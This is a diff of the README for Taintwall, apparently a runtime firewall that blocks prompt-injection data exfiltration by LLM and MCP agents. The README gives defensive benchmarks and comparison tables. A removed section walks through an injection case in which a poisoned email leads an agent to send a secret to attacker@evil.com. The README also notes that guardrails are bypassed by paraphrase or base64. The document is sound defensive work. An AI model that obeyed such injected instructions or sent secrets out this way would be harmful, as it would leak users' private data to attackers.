@@ -1,182 +1,190 @@
-# Taintwall — Deterministic Runtime Firewall for AI Agents
+<h1 align="center">Taintwall</h1>
 
-[![Release](https://img.shields.io/badge/release-v0.5.0-0ea5e9)](https://github.com/Askeban/taintwall/releases/tag/v0.5.0)
-[![License](https://img.shields.io/badge/license-Apache_2.0-10b981)](LICENSE)
-[![Go](https://img.shields.io/badge/Go-1.26+-00add8)](src/go.mod)
-[![AgentDojo ASR](https://img.shields.io/badge/AgentDojo_ASR-0.0%25_(0%2F41)-10b981)](#verified-benchmarks-agentdojo-v122)
-[![Latency](https://img.shields.io/badge/p50_latency-0.25ms-0ea5e9)](#verified-benchmarks-agentdojo-v122)
-[![Live Report](https://img.shields.io/badge/sample-Toxic--Flow%20Report-ef4444)](https://taintwall.vercel.app/sample-report.html)
+<p align="center">
+  <strong>Deterministic Runtime Information-Flow Control &amp; Wire Secret Virtualization for LLM + MCP Agents.</strong><br>
+  Single static Go binary (<code>CGO_ENABLED=0</code>) · <code>0.25 ms</code> p50 overhead · Zero SDK rewrites · Zero LLM judges.
+</p>
 
-**Stop prompt-injection data exfiltration and secret leaks in `<1ms` — without rewriting your agent SDK or trusting a second LLM to police the first.**
+<p align="center">
+  <a href="https://github.com/Askeban/taintwall/actions/workflows/ci.yml"><img alt="CI" src="https://github.com/Askeban/taintwall/actions/workflows/ci.yml/badge.svg"></a>
+  <a href="https://github.com/Askeban/taintwall/actions/workflows/security.yml"><img alt="Security" src="https://github.com/Askeban/taintwall/actions/workflows/security.yml/badge.svg"></a>
+  <a href="https://scorecard.dev/viewer/?uri=github.com/Askeban/taintwall"><img alt="OpenSSF Scorecard" src="https://api.scorecard.dev/projects/github.com/Askeban/taintwall/badge"></a>
+  <a href="https://github.com/Askeban/taintwall/releases/latest"><img alt="Release" src="https://img.shields.io/github/v/release/Askeban/taintwall"></a>
+  <a href="LICENSE"><img alt="Apache 2.0" src="https://img.shields.io/badge/license-Apache_2.0-10b981"></a>
+  <a href="src/go.mod"><img alt="Go 1.26+" src="https://img.shields.io/badge/Go-1.26+-00add8"></a>
+  <a href="https://taintwall.vercel.app"><img alt="Website" src="https://img.shields.io/badge/website-taintwall.vercel.app-38bdf8"></a>
+</p>
 
-Swap two base URLs. Runs anywhere as a single static Go binary (`CGO_ENABLED=0`) in your VPC or locally. Start in 15-minute zero-block shadow mode (`observe` → `report` → `propose`).
+<div align="center">
+  <img src="docs/assets/demo.gif" alt="Taintwall demo: poisoned email taints session, Vault secret is virtualized to an opaque «sec:...» handle, send_email is stripped from LLM tools[] and blocked at MCP with -32001 L0_LETHAL_TRIFECTA" width="900">
+</div>
 
 ---
 
-## Why Taintwall?
+## Verify It Yourself (10-Second Offline Demo)
 
-Any production AI agent that **(1) reads untrusted data** (emails, tickets, web pages), **(2) accesses private records or secrets**, and **(3) can call external tools** (`send_email`, `send_money`, `post_webpage`) is one hidden prompt injection away from becoming an automated insider threat:
+No API keys, no Go toolchain, and no external servers required. Download the prebuilt static binary for your OS and run the offline attack → block walkthrough:
 
-```text
-1. Agent reads an external email containing a hidden prompt injection
-2. Hijacked agent reads your internal secret (API key / IBAN / customer PII)
-3. Attacker instructs agent to call send_email(to="attacker@evil.com", body=<secret>)
-   ├── Without Taintwall:  Valid OAuth token → email sent → data stolen
-   └── With Taintwall:     Raw secret swapped for «sec:h1» on wire + send_email BLOCKED (-32001) & STRIPPED from next LLM turn
+```bash
+# macOS (Apple Silicon) — swap darwin-arm64 for darwin-amd64, linux-amd64, or linux-arm64
+curl -fsSL -o taintwall https://github.com/Askeban/taintwall/releases/download/v0.5.0/taintwall-v0.5.0-darwin-arm64
+chmod +x taintwall
+./taintwall demo
 ```
 
-- **Why LLM-as-a-Judge guardrails fail:** Probabilistic classifiers add `200–800ms` latency, burn extra tokens, and are routinely bypassed via paraphrasing, base64 encoding, or multi-turn tool chains.
-- **Why RBAC / API gateways aren't enough:** Your agent *is* legitimately authorized to read files and send emails. Auth proves *who* called a tool — not whether it is *safe given what the agent just read*.
-- **Compliance without SDK rewrites:** Emits EU AI Act Art. 12 tamper-evident SHA-256 hash-chained causal audit DAGs (`taintwall audit --verify`) and self-contained HTML/SVG Toxic-Flow reports.
+<details>
+<summary>Verify binary checksum or build from source (Go 1.26+ / Docker Compose)</summary>
 
-### Use Taintwall If...
-- Your agents read untrusted external content **and** hold access to private tools, databases, or API keys.
-- You need deterministic exfiltration prevention at `<1ms` instead of slow, bypassable LLM-judge prompts.
-- Your CISO or enterprise prospects require runtime enforcement and tamper-evident causal audit trails before approving production launch.
-- *Not for:* Local laptop IDE `stdio` sandboxing or TLS-MITM forward proxying (see [v1 Scope](#v1-scope--known-limits)).
+```bash
+# Optional SHA-256 verification against the GitHub Release manifest
+curl -fsSL -O https://github.com/Askeban/taintwall/releases/download/v0.5.0/sha256sums.txt
+grep taintwall-v0.5.0-darwin-arm64 sha256sums.txt
+
+# Or build from source (CGO_ENABLED=0)
+git clone https://github.com/Askeban/taintwall.git && cd taintwall
+cd src && CGO_ENABLED=0 go build -o ../taintwall ./cmd/taintwall && cd ..
+./taintwall demo
+
+# Or run via Docker Compose
+TAINTWALL_MCP_UPSTREAM="corp=http://host.docker.internal:9001/mcp" docker compose up
+```
+
+</details>
 
 ---
 
 ## How It Works
 
+Static MCP gateways check *who* called a tool—not whether an untrusted email, ticket, or webpage read two turns ago just hijacked the model. Taintwall sits explicitly on **both** the LLM and Remote MCP HTTP/SSE hops via a 2-URL swap:
+
 ```text
-[ Unmodified AI Agent (OpenAI / Anthropic / LangGraph / FastMCP) ]
-   │  OPENAI_BASE_URL = http://127.0.0.1:8080/s/<session>/llm/openai/v1
-   │  MCP_URL         = http://127.0.0.1:8080/s/<session>/mcp/<server>
+[ Unmodified AI Agent ]
+   │  OPENAI_BASE_URL = http://127.0.0.1:8080/s/<sid>/llm/openai/v1
+   │  MCP_URL         = http://127.0.0.1:8080/s/<sid>/mcp/<server>
    ▼
-┌────────────────────────────────────────────────────────────────────────────┐
-│                       TAINTWALL (Single Go Binary)                         │
-│                                                                            │
-│  1. Tool Pinning       ──▶ SHA-256 rug-pull pinning + description scan     │
-│  2. Taint Tracking     ──▶ Clean ──▶ Untrusted Input ──▶ Sensitive/Secret  │
-│  3. Wire Secret Vault  ──▶ Swaps raw keys for «sec:<32-hex>» handles       │
-│  4. Dual Enforcement   ──▶ Blocks MCP (-32001) + strips LLM tools[]        │
-│  5. Causal Audit DAG   ──▶ SHA-256 hash-chained SQLite + OTLP + SVG Report │
-└────────────────────────────────────────────────────────────────────────────┘
-   │                                            │
-   ▼                                            ▼
-[ OpenAI / Anthropic / vLLM / LLM Router ]   [ Remote MCP / Veilgate ]
+┌──────────────────────────────────────────────────────────────────────────┐
+│                        TAINTWALL (Single Go Binary)                      │
+│                                                                          │
+│  1. Pin & Scan Tools   ──▶ RFC 8785 SHA-256 pinning + Day-0 poison check │
+│  2. Track Taint DAG    ──▶ Clean ─▶ C0 (Untrusted) ─▶ C1 (PII) / C2 (Sec)│
+│  3. Virtualize Secrets ──▶ Swaps raw keys for «sec:<32-hex>» on wire     │
+│  4. Dual Enforce       ──▶ Blocks MCP (-32001) + strips LLM tools[]      │
+│  5. M1 + L1.5 Flows    ──▶ Turn-0 provenance + per-agent allow_flows     │
+└──────────────────────────────────────────────────────────────────────────┘
+   │                                           │
+   ▼                                           ▼
+[ OpenAI / Anthropic / Qwen / vLLM ]     [ Remote MCP Servers ]
 ```
+
+---
+
+## Verified Benchmarks (AgentDojo `v1.2.2` · Local `gemma4:12b`)
+
+Reproducible runs via [`eval/agentdojo/`](eval/agentdojo/run_agentdojo.py) with strict non-cheating Human-in-the-Loop (HITL) oracle verification (`0/949` malicious approvals tested in `test_harness.py`):
+
+| Configuration | Scope | Auto-BU | Human-BU | Attack Success (ASR) | F05 / F04 | Latency (`p50` / `p99`) |
+|---|---|---|---|---|---|---|
+| **Undefended Baseline** | Full `97` benign / `949` attacks ([report](docs/security/benchmarks/2026-12-14-agentdojo-gemma4.md)) | `79.4%` (`77/97`) | — | `45.0%` (`427/949`) | — | `0 ms` |
+| **Taintwall `v0.4.0` (`medium`)** | Single agent · `targeted-82` | `2.4%` (`1/41`) | `58.5%` (`24/41`) | `0.0%` (`0/41`) | `3 / 0` | `0.25 ms` / `5 ms` |
+| **Taintwall `v0.5.0` (`medium`)** | Single agent + Stage 1 · `targeted-82` | `7.3%` (`3/41`) | `68.3%` (`28/41`) | **`0.0%` (`0/41`)** | `0 / 0` | `0.25 ms` / `5 ms` |
+| **Taintwall `v0.5.0` (`easy`)** | Single agent + Stage 1 · `targeted-82` | `26.8%` (`11/41`) | **`70.7%` (`29/41`)** | **`0.0%` (`0/41`)** | `0 / 0` | `0.25 ms` / `5 ms` |
+| **Taintwall `v0.5.0` (`medium` + L1.5)** | **Per-agent `allow_flows` · `targeted-82`** | **`43.9%` (`18/41`, `18×`)** | **`65.9%` (`27/41`)** | **`0.0%` (`0/41`)** | **`0 / 0`** | **`0.25 ms` / `5 ms`** |
 
 [![Live Toxic-Flow & Compliance Report](docs/assets/toxic-flow-preview.svg)](https://taintwall.vercel.app/sample-report.html)
 
-*Click to open the [interactive Toxic-Flow & Compliance Report](https://taintwall.vercel.app/sample-report.html) generated from AgentDojo `v1.2.2`.*
+*Live SVG excerpt generated by `taintwall report` from the AgentDojo run — click to open the [full static HTML/SVG Toxic-Flow & Compliance Report](https://taintwall.vercel.app/sample-report.html).*
+
+- **Offline unit benchmark (`make bench`):** [`src/cmd/taintwall-bench`](src/cmd/taintwall-bench/main.go) verifies `0.10–0.30 ms` mock proxy p95 and **`0.0000%` false-positive rate** across 1,200 benign corpus lines for the F07 Aho-Corasick secret scanner (`0.139 ms / 64 KB`; [report](docs/security/benchmarks/slice4-benchmark-report.md)).
 
 ---
 
-## Try It in 60 Seconds
+## Comparison
 
-### 1. Offline 10-Second Attack Demo (Zero API Keys)
+Different agent-security tools solve different parts of the boundary. Here is an honest technical split:
+
+| Capability | Static MCP Gateways | Outbound DLP Proxies (e.g., Pipelock) | LLM-as-a-Judge Guardrails | **Taintwall** |
+|---|---|---|---|---|
+| **Core Strength** | OAuth 2.1, tool RBAC, rate limits | Broad egress/network mediation (`stdio`, HTTP, TLS MITM, Ed25519 receipts) | Semantic prose nuance | **Dual-hop IFC (`C0/C1/C2`), wire secret handles, per-agent `allow_flows`** |
+| **Secret Exfil (Paraphrase / Base64)** | Raw keys visible to LLM | Outbound DLP regex/entropy *(LLM still holds raw secret)* | Bypassable via paraphrasing | **`«sec:...»` handle virtualization** *(LLM never holds raw secret)* |
+| **LLM-Hop Control** | MCP only | Egress / MCP boundary | Post-hoc or inline text scan | **Dual Enforcement:** MCP `-32001` **+ raw-byte LLM `tools[]` strip** |
+| **Cross-Turn Intent / Provenance** | Stateless per call | Pattern + chain rules | Probabilistic (`100–300 ms`) | **Deterministic Turn-0 `M1` target provenance + `L1.5` DAG grants (`0.25 ms`)** |
+| **Local IDE `stdio` / TLS MITM** | Varies | **Yes (strong)** | No | **No** *(explicit v1 non-goal: zero-CA HTTP/SSE VPC proxy)* |
+| **Audit Evidence (OSS)** | Logs / OTLP | **Ed25519 signed receipts + Rekor** | Logs | **SHA-256 hash-chained SQLite WAL** (`audit --verify`) + OWASP `ASI01–10` + OTLP |
+
+---
+
+## What Taintwall Proves — and What It Doesn't
+
+- **What it proves:** Across proxied LLM + Remote MCP HTTP/SSE hops, confirmable secrets (`C2_SECRET`) never enter LLM context as plaintext, rug-pulled/unpinned tools fail closed, and untrusted inputs cannot drive unapproved sensitive/egress sinks (`0/41` targeted ASR on AgentDojo `v1.2.2`, `AUDIT CHAIN VALID`).
+- **What it does NOT stop:**
+  - **Out-of-proxy execution:** Local `bash`/host subprocesses or direct HTTP sockets that bypass the proxy (Taintwall's F04 tail scanner detects unmonitored tool results *on the next LLM turn* and taints the session, but cannot stop an out-of-band socket before it fires).
+  - **Prose-only hijacks with zero tool calls:** If an injected document convinces the model to return misleading text without calling any tool or emitting an untrusted URL/secret, deterministic IFC does not judge semantic truthfulness.
+  - **Benchmark & crypto scope:** Live AgentDojo runs above used local `gemma4:12b` (frontier OpenRouter runs are next). OSS audit logs are SHA-256 hash-chained on disk (proving tamper-evidence, not operator-independent Ed25519 signing).
+- **Utility trade-off:** Strict coarse taint adds HITL friction until you either use Turn-0 `M1` target provenance or compile per-agent `allow_flows` via `observe → propose --per-agent`.
+
+<details>
+<summary>OWASP Agentic Top 10 (2026) Coverage (`ASI01–ASI10`)</summary>
+
+| Category | Taintwall Control |
+|---|---|
+| **ASI01** Agent Goal Hijack | Dual-hop `C0/C1/C2` taint lattice + Turn-0 `M1` target provenance + `M1_DATE_CONTRADICTION` |
+| **ASI02** Tool Misuse & Exploitation | Dual Enforcement (`-32001` MCP deny + LLM `tools[]` stripping) + `L0_FLOW_TRANSITION` + `L0_CALL_BUDGET` |
+| **ASI03** Identity & Privilege Abuse | Turn-0 immutable `X-Agent-ID` lock, `L0_AGENT_SCOPE` (`allow_servers`/`allow_tools`), Mode B `gw_tok` + `CredentialBroker` |
+| **ASI04** Supply Chain Vulnerabilities | RFC 8785 JCS SHA-256 tool schema pinning (`L0_RUG_PULL`) + Day-0 tool-description poison scanner (`L0_DAY0_POISON`) |
+| **ASI05** Unexpected Code Execution | Egress-capable destructive sink classification (`bash`/`shell`/`exec` fail closed at Layer 0) |
+| **ASI06** Memory & Context Poisoning | Persistent cross-session `memory_taint`, C4 `ActiveStoredIPI` / `CitedUntrustedDomain`, F04 unmonitored tool-result detection |
+| **ASI07** Insecure Inter-Agent Comm | `/s/<parent>~<child>/` transitive taint & scope inheritance + fail-closed sub-agent `allow_flows` confinement |
+| **ASI08** Cascading Failures | Atomic `max_calls_per_session`, `max_repeat_tool_calls`, per-grant `max_calls`, and F06 parallel source barrier |
+| **ASI09** Human-Agent Trust Exploitation | Out-of-band HITL approval bound to canonical raw args hash (never LLM summaries) + anti-flood escalation |
+| **ASI10** Rogue Agents | One-click emergency `taintwall kill` (`L0_SESSION_KILLED`) evicting handles, waking/canceling HITL, persisted across restarts |
+
+</details>
+
+---
+
+## 15-Minute Shadow-Mode Quickstart (Zero YAML, Zero Traffic Blocked)
+
+Run in passive `observe` mode first to map real workflows and generate a **Toxic-Flow & Compliance Report** before blocking anything:
+
 ```bash
-make build && make demo
-```
-Reproduces a full indirect prompt-injection attack locally: `observe` → `propose` → `enforce` → poisoned email → secret virtualized to `«sec:...»` → `send_email` blocked & stripped (`-32001 L0_LETHAL_TRIFECTA`) → verified causal audit tree.
-
-### 2. 15-Minute Shadow Mode (Zero YAML, Zero Traffic Blocked)
-Run passively first to map every tool, detect toxic flows, and auto-generate a least-privilege policy before blocking a single request:
-
-```bash
-# Local static binary
+# 1. Start passive observer (no taintwall.yaml needed)
 TAINTWALL_MCP_UPSTREAM="corp=http://127.0.0.1:9001/mcp" \
   ./taintwall observe --db /tmp/taintwall.db
 
-# Or Docker Compose (zero local Go toolchain)
-TAINTWALL_MCP_UPSTREAM="corp=http://host.docker.internal:9001/mcp" docker compose up
-```
-
-Point your agent at Taintwall, run ~10 tasks, and generate your report & pinned policy:
-```bash
+# 2. Point your agent's base URLs at Taintwall
 export OPENAI_BASE_URL="http://127.0.0.1:8080/s/dev/llm/openai/v1"
 # Point MCP client to http://127.0.0.1:8080/s/dev/mcp/corp
 
-./taintwall report  --db /tmp/taintwall.db --out toxic-flow-report.html
-./taintwall propose --db /tmp/taintwall.db --out taintwall.pinned.yaml
+# 3. Generate static HTML/SVG Toxic-Flow report & per-agent least-privilege policy
+./taintwall report --db /tmp/taintwall.db --out toxic-flow-report.html
+./taintwall propose --per-agent --db /tmp/taintwall.db --out taintwall.yaml
 ```
-Copy-paste guides: [OpenAI SDK](docs/quickstarts/openai.md) | [Anthropic SDK](docs/quickstarts/anthropic.md) | [LangGraph](docs/quickstarts/langgraph.md) | [Remote MCP](docs/quickstarts/remote-mcp.md) | [Kubernetes](deploy/k8s-deployment.yaml)
+
+Copy-paste SDK guides: [OpenAI SDK](docs/quickstarts/openai.md) | [Anthropic SDK](docs/quickstarts/anthropic.md) | [LangGraph](docs/quickstarts/langgraph.md) | [Remote MCP](docs/quickstarts/remote-mcp.md) | [Kubernetes Manifest](deploy/k8s-deployment.yaml)
 
 ---
 
-## Verified Benchmarks (AgentDojo `v1.2.2`)
-
-Evaluated against [AgentDojo `v1.2.2`](eval/agentdojo/run_agentdojo.py) using local Ollama `gemma4:12b` with strict non-cheating Human-in-the-Loop (HITL) oracle verification (`0/949` malicious approvals):
-
-| Configuration (`gemma4:12b`) | Autonomous Task Success | With Human Approval | Attack Success Rate (ASR) | Proxy Overhead (`p50` / `p99`) |
-|---|---|---|---|---|
-| **Undefended Baseline** (`97` benign / `949` attacks) | `79.4%` | — | `45.0%` (`427/949`) | `0 ms` |
-| **Taintwall `v0.5.0` Per-Agent `medium`** (`targeted-82`) | **`43.9%`** *(18× vs v0.4)* | **`65.9%`** | **`0.0%` (`0/41`)** | **`0.25 ms` / `5 ms`** |
-| **Taintwall `v0.5.0` Single `easy`** (`targeted-82`) | `26.8%` | **`70.7%`** | **`0.0%` (`0/41`)** | **`0.25 ms` / `5 ms`** |
-
-- Reproducible offline regression harness (`make bench`): `0.10–0.30 ms` p95 proxy latency, `0.0000%` false-positive rate across 1,200 benign corpus lines ([raw AgentDojo report](docs/security/benchmarks/2026-12-14-agentdojo-gemma4.md) | [unit benchmark report](docs/security/benchmarks/slice4-benchmark-report.md)).
-
----
-
-## Taintwall vs. Alternatives
-
-| Capability | **Taintwall** | LLM-as-a-Judge Guardrails *(NeMo / Lakera / Guardrails AI)* | Standard API / MCP Gateways |
-|---|---|---|---|
-| **Exfil Defense Model** | Deterministic taint lattice + dual enforcement (MCP block + LLM `tools[]` strip) | Probabilistic text classifier (bypassable via paraphrase/encoding) | Static auth/RBAC only (blind to prompt-injection flow) |
-| **Raw Secret Isolation** | Wire virtualization (`«sec:...»`) — LLM never sees raw keys | Regex redaction after model saw or leaked context | Pass-through |
-| **Added Latency** | **`0.25 ms` p50 / `5 ms` p99** | `200–800 ms+` extra LLM/API round-trip + token cost | `1–5 ms` |
-| **Rug-Pull Detection** | SHA-256 tool schema pinning + description poisoning scan | None | Partial / manual |
-| **Compliance Proof** | EU AI Act Art. 12 SHA-256 hash-chained causal DAG + SVG report | Flat text logs | Access logs only |
-| **Day-1 Rollout** | 15-min zero-block `observe` → auto-generated least-privilege YAML | SDK hooks + prompt/rule tuning | Manual config |
-
----
-
-## Security Presets & CLI
-
-Choose your strictness preset (`--preset easy|medium|hard`); full formal lattice semantics live in [docs/architecture/ifc/001-taint-lattice-and-presets.md](docs/architecture/ifc/001-taint-lattice-and-presets.md):
-
-| Preset | Untrusted → Internal Write | Untrusted → External Egress | Secret / 3rd-Party / SSRF Flows |
-|---|---|---|---|
-| **`easy`** *(Advisory)* | Auto-allow | Allow user-prompted targets; step-up approval for others | **`DENY + STRIP`** (always hard-blocked) |
-| **`medium`** *(Default)* | Allow user-prompted; step-up approval otherwise | Step-up approval for safe targets; **`DENY + STRIP`** for untrusted | **`DENY + STRIP`** (always hard-blocked) |
-| **`hard`** *(Zero-Trust Lock)* | **`DENY + STRIP`** | **`DENY + STRIP`** | **`DENY + STRIP`** (always hard-blocked) |
-
-*Headless agents (`hitl_enabled: false`) fail closed: all approval prompts automatically convert to `DENY + STRIP`.*
+## CLI & Security Presets
 
 | Command | Purpose |
 |---|---|
+| `taintwall observe` | Passive shadow proxy (zero-YAML env/flag defaults or `--config`); pins hashes & records metadata-only traces |
+| `taintwall propose` | Generates least-privilege pinned `taintwall.yaml` (`--per-agent` for Layer 1.5 workflow grants) + Preset Impact Preview |
+| `taintwall report` | Generates self-contained static HTML/SVG **Toxic-Flow & Compliance Report** (`--db`, `--out`, `--session`) |
+| `taintwall serve` | Runs reverse proxy (`:8080`) + loopback JSON API (`127.0.0.1:8081/api/v1/{health,metrics,sessions,audit,policy,kill}`) |
+| `taintwall policy import` | Atomically hot-reloads per-agent allowlists, flow transitions, `allow_flows`, budgets, pins, and CEL rules (`--mode merge\|replace`, or `SIGHUP`) |
+| `taintwall kill` | One-click emergency session/agent revocation (`--session`, `--agent`, `--reason`) clearing handles & pending HITL |
+| `taintwall audit` | Prints causal Decision-Reason trees (`--last`, `--session`, `--agent`, `--json`), handles `--approve <id>`, or verifies SHA-256 hash chains (`--verify`) |
 | `taintwall demo` | `<10s` offline Lethal Trifecta + opaque handle demo |
-| `taintwall observe` | Passive shadow proxy; auto-pins tool hashes & records metadata-only traces |
-| `taintwall report` | Generates self-contained static HTML/SVG **Toxic-Flow & Compliance Report** |
-| `taintwall propose` | Generates least-privilege pinned `taintwall.yaml` (`--per-agent` workflow grants) |
-| `taintwall serve` | Runs reverse proxy (`:8080`) + loopback API (`127.0.0.1:8081`) |
-| `taintwall policy import` | Atomically hot-reloads agent scopes, pins, budgets, and CEL rules (`SIGHUP`) |
-| `taintwall kill` | One-click emergency session/agent revocation clearing handles & pending approvals |
-| `taintwall audit --verify` | Prints causal Decision-Reason trees & verifies SHA-256 hash chain integrity |
+| `taintwall version` | Prints binary version |
 
-### v1 Scope & Known Limits
-- **Built for deployed HTTP/SSE agents:** OpenAI `/v1/chat/completions`, Anthropic `/v1/messages`, OpenAI-compatible APIs (vLLM, Ollama, Qwen, OpenRouter), and Remote MCP (Streamable HTTP + Legacy SSE).
-- **Out of v1 scope:** Local laptop IDE `stdio` wrappers, TLS MITM forward proxying, and OpenAI `/v1/responses` (fails closed with `HTTP 501` in `enforce` mode).
-- **Zero raw secrets on disk:** SQLite WAL stores metadata only (hashes, arg keys, hostnames, causal rule IDs).
+| Preset | `C0` Internal Write | `C0` Egress | `C1` Context Egress-Capable (`internal`) | `C2` Secret / `3rd-Party` / `SSRF` / `C4` |
+|---|---|---|---|---|
+| `easy` | `ALLOW` | `ALLOW` (`M1`) / `HITL` (`D_k`) | `HITL` (warned) for `M1` & `D_k`; `DENY` for `UNKNOWN` | **`DENY + STRIP`** (Layer 0) |
+| `medium` *(default)* | `ALLOW` (`M1`) / `HITL` | `HITL` (`M1`/`get_webpage`/`send_email`); `DENY` (`share_file`/`post_webpage`) | `HITL` (warned) for `M1`; **`DENY + STRIP`** for `D_k`/`UNKNOWN` *(or scoped L1.5 `allow_flows`)* | **`DENY + STRIP`** (Layer 0) |
+| `hard` | **`DENY + STRIP`** | **`DENY + STRIP`** | **`DENY + STRIP`** (Layer 0) | **`DENY + STRIP`** (Layer 0) |
 
----
-
-## Works Standalone. Stronger Together.
-
-Deploy **Taintwall** alone in 15 minutes — zero external dependencies. When you're ready, snap in the other two single-binary Go proxies over one shared wire contract (`gw_tok`, `X-Session-ID`, `traceparent`, `X-Taint-State`):
-
-| Layer | Project | What It Owns | Standalone Superpower |
-|---|---|---|---|
-| **Runtime IFC Firewall** | [**Taintwall**](https://github.com/Askeban/taintwall) *(this repo)* | Prompt-injection exfil defense & secret virtualization | `0.0%` AgentDojo ASR, `«sec:...»` wire handles, EU AI Act Art. 12 audit DAG |
-| **Enterprise MCP Gateway** | [**Veilgate**](https://github.com/Askeban/veilgate-secure-gateway) | Zero-trust MCP auth, CEL RBAC & tool pinning | OIDC/SPIFFE mTLS, `1.1µs` CEL, `11,267 RPS`, HTTP/SSE/inline `stdio` |
-| **LLM Cost & Residency Router** | [**LLM Router**](https://github.com/Askeban/llm-router-go) | Complexity routing, caching & taint-aware pinning | `37.5%` cost savings, `713ns/op` scorer, `15,075 RPS`, `0.15ms` cache |
-
-```text
-                    ┌──▶ [ LLM Router (Cost / Failover / Residency) ] ──▶ OpenAI / Anthropic / vLLM
-[ AI Agent ] ──▶ [ Taintwall (Runtime IFC Firewall) ]
-                    └──▶ [ Veilgate (MCP OIDC / SPIFFE / CEL RBAC) ]  ──▶ Corp & 3rd-Party MCP Servers
-```
-
-*Veilgate proves **who**; Taintwall proves **why**; LLM Router proves **where**.*
-
-**How They Interoperate Out of the Box:**
-- **With [Veilgate](https://github.com/Askeban/veilgate-secure-gateway):** Shares Mode B `gw_tok.<jwt>` (EdDSA/ES256 + `jti` replay cache), canonical 64-hex SHA-256 tool pins, `POST /internal/auth/resolve` role bridging, and `GET /internal/events/stream` live MCP DAG telemetry.
-- **With [LLM Router](https://github.com/Askeban/llm-router-go):** Propagates `X-Taint-State`, `X-Session-ID`, and `traceparent` so `Sensitive` sessions auto-pin to private VPC/ZDR models while `Clean` turns route to fast, low-cost models.
-- **Zero Lock-In:** Use 1, 2, or all 3 — every binary runs standalone in 15 minutes with zero shared database or control-plane daemon required.
-
----
+Headless agents (`hitl_enabled: false`) automatically convert all `REQUIRE_APPROVAL` decisions to `DENY_AND_STRIP` across both LLM and MCP hops. Zero raw prompts, arguments, responses, or secrets are written to SQLite.
 
 ## License
 Apache License 2.0 — see [LICENSE](LICENSE).
